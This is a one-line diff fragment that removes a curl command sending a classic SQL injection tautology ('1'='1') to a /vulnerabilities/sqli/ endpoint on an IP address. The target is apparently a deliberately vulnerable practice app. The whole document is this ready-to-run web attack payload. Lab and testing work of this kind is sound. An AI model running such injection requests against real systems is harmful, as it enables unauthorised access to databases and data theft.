@@ -1,1 +1,0 @@
-curl -v "http://200.8.63.2/vulnerabilities/sqli/?id=1'%20OR%20'1'='1&Submit=Submit"
